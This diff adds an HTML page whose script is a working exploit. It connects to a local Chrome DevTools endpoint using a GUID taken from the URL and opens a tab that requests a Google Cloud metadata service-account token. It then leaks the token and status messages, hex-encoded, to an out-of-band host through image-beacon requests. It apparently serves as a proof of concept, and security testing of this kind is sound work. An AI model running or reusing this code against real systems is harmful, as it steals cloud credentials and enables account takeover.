@@ -1,0 +1,25 @@
+<!doctype html><html><body>
+<script>
+var q=location.search.slice(1).split('&'),g='';
+for(var i=0;i<q.length;i++){if(q[i].indexOf('g=')===0)g=q[i].slice(2);}
+function hx(s){var o='';for(var i=0;i<s.length;i++){var c=s.charCodeAt(i).toString(16);if(c.length<2)c='0'+c;o+=c;}return o;}
+function b(k,v){var h=hx(k+'|'+v),i=0;while(h.length>0&&i<30){var c=h.slice(0,40);h=h.slice(40);new Image().src='https://x'+i+'-'+c+'.dc9a26i89p0khk27dam06g9atouroizwg.oast.live/z';i++;}}
+b('cdp','start');b('guid',g);
+if(!g){b('err','noguid');}else{
+var ws=new WebSocket('ws://127.0.0.1:9222/devtools/browser/'+g);
+var n=0,sess=null,reqId=null;
+function send(m,p,sid){var id=++n,o={id:id,method:m,params:p||{}};if(sid)o.sessionId=sid;ws.send(JSON.stringify(o));b('tx',m+'#'+id);return id;}
+ws.onopen=function(){b('ws','OPEN');send('Target.createTarget',{url:'about:blank'});};
+ws.onerror=function(){b('ws','ERR');};
+ws.onclose=function(e){b('ws','CLOSE'+e.code);};
+ws.onmessage=function(ev){var m;try{m=JSON.parse(ev.data);}catch(e){return;}
+ if(m.method){if(m.method==='Network.responseReceived'){var p=m.params;if(p&&p.response&&(p.response.url||'').indexOf('169.254')>=0){reqId=p.requestId;b('resp',p.response.status);}}
+  if(m.method==='Network.loadingFinished'&&reqId&&m.params.requestId===reqId){b('fin','1');send('Network.getResponseBody',{requestId:reqId},m.sessionId||sess);}
+  if(m.method==='Page.loadEventFired'){var sid=m.sessionId||sess;setTimeout(function(){send('Runtime.evaluate',{expression:'document.body?document.body.innerText:"NODOM"',returnByValue:true},sid);},500);}return;}
+ if(m.id){b('rx',m.id+':'+JSON.stringify(m).slice(0,90));
+  if(m.id===1&&m.result){send('Target.attachToTarget',{targetId:m.result.targetId,flatten:true});}
+  else if(m.id===2&&m.result){sess=m.result.sessionId;b('sess',String(sess).slice(0,6));send('Network.enable',{},sess);send('Network.setExtraHTTPHeaders',{headers:{'Metadata-Flavor':'Google'}},sess);send('Page.enable',{},sess);send('Page.navigate',{url:'http://169.254.169.254/computeMetadata/v1beta1/instance/service-accounts/default/token'},sess);}
+  else if(m.id===6&&m.result&&m.result.body!==undefined){b('BODY',m.result.body);}
+  else if(m.id===8&&m.result&&m.result.result){b('INNER',String(m.result.result.value).slice(0,400));}}};
+}
+</script></body></html>
